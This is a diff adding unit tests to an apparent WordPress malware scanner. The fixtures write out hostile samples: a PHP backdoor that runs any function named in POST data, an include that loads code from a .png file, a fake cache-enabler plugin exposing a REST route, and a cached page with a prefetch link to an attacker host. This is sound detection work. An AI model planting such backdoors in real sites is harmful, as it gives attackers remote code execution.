@@ -31,6 +31,80 @@ class ScanTests(unittest.TestCase):
             self.assertEqual(result["findings"][0]["line"], 2)
             self.assertFalse(result["errors"])
 
+    def test_request_variadic_call_and_media_include_loaders(self):
+        with tempfile.TemporaryDirectory() as directory:
+            root = Path(directory)
+            (root / "bootstrap.php").write_bytes(
+                b"<?php\n\n$aa_bb = $_POST;\nif(isset($aa_bb['k1'])) {\n\t$fn = $aa_bb['k2'];\n"
+                b"\t$args = $aa_bb['k3'];\n\t$fn(...$args);\n}/**\n * Bootstrap.\n */\n"
+            )
+            (root / "timezone_open-abc.php").write_bytes(b"<?php\ninclude '/var/www/html/wp-content/5253c952.png';\n")
+            rules = {item["rule"] for item in scanner.scan_tree(root)["findings"]}
+            self.assertIn("request-variadic-call", rules)
+            self.assertIn("media-include-loader", rules)
+
+    def test_cache_php_fake_cache_enabler_and_poisoned_hint_are_reported(self):
+        with tempfile.TemporaryDirectory() as directory:
+            root = Path(directory)
+            drop = root / "wp-content" / "cache" / "background-css" / "1" / "evil.example"
+            drop.mkdir(parents=True)
+            (drop / "thin.php").write_bytes(b"<?php echo 1;")
+            (drop / "index.php").write_bytes(b"<?php // Silence is golden.")
+            plugin = root / "wp-content" / "plugins" / "cache-enabler"
+            plugin.mkdir(parents=True)
+            (plugin / "cache-enabler.php").write_bytes(
+                b"<?php\nadd_action('rest_api_init', function () {\n"
+                b"  register_rest_route('ce/v1', '/sync', array());\n});\n")
+            page = root / "wp-content" / "cache" / "wp-rocket" / "site" / "faqs"
+            page.mkdir(parents=True)
+            (page / "index-https.html").write_bytes(
+                b'<link data-rocket-prefetch href="https://evil.example/thin.php?x=rel=stylesheet" '
+                b'rel="dns-prefetch">')
+            findings = scanner.scan_tree(root)["findings"]
+            by_rule = {(item["rule"], item["path"]) for item in findings}
+            self.assertIn(("executable-cache-review",
+                           "wp-content/cache/background-css/1/evil.example/thin.php"), by_rule)
+            self.assertIn(("fake-cache-enabler-rest",
+                           "wp-content/plugins/cache-enabler/cache-enabler.php"), by_rule)
+            self.assertIn(("poisoned-rocket-hint",
+                           "wp-content/cache/wp-rocket/site/faqs/index-https.html"), by_rule)
+            self.assertNotIn("wp-content/cache/background-css/1/evil.example/index.php",
+                             {item["path"] for item in findings})
+
+    def test_web_root_shell_and_rocket_php_sidecar_are_reported(self):
+        with tempfile.TemporaryDirectory() as directory:
+            root = Path(directory)
+            for core in ("index.php", "wp-login.php", "wp-config.php", "xmlrpc.php", "wp-settings.php"):
+                (root / core).write_bytes(b"<?php\n")
+            (root / "wpr-7472fa8e2e4fcde3.php").write_bytes(b"<?php echo 1;")
+            (root / "wpr-7472fa8e2e4fcde3.php.json").write_bytes(b"[]")
+            (root / "wp-content").mkdir()
+            (root / "wp-content" / "style.css.json").write_bytes(b"[]")
+            by_rule = {(f["rule"], f["path"]) for f in scanner.scan_tree(root)["findings"]}
+            self.assertEqual(by_rule, {("unexpected-root-php", "wpr-7472fa8e2e4fcde3.php"),
+                                       ("rocket-php-sidecar", "wpr-7472fa8e2e4fcde3.php.json")})
+
+    def test_ordinary_rocket_cache_and_hints_do_not_trigger(self):
+        with tempfile.TemporaryDirectory() as directory:
+            page = Path(directory) / "wp-content" / "cache" / "wp-rocket" / "site"
+            page.mkdir(parents=True)
+            (page / "index-https.html").write_bytes(
+                b'<link href="https://fonts.googleapis.com" rel="preconnect">'
+                b'<link rel="stylesheet" href="https://site/wp-content/themes/t/style.css">'
+                b'<a href="https://site/wp-login.php?redirect=1">x</a>')
+            (page / "style.css").write_bytes(b"body{background:url(a.png)}")
+            self.assertEqual(scanner.scan_tree(directory)["findings"], [])
+
+    def test_ordinary_variadic_calls_and_includes_do_not_trigger(self):
+        with tempfile.TemporaryDirectory() as directory:
+            (Path(directory) / "normal.php").write_bytes(
+                b"<?php\n$data = $_POST;\n$name = sanitize_text_field($data['name'] ?? '');\n"
+                b"function sum(...$n) { return array_sum($n); }\n$total = sum(...$values);\n"
+                b"include __DIR__ . '/template.php';\n$img = '/logo.png';\n"
+            )
+            (Path(directory) / "input.js").write_bytes(b"const icon = require('./icon.png');\n")
+            self.assertEqual(scanner.scan_tree(directory)["findings"], [])
+
     def test_ordinary_php_and_cookie_access_do_not_trigger(self):
         with tempfile.TemporaryDirectory() as directory:
             (Path(directory) / "normal.php").write_bytes(
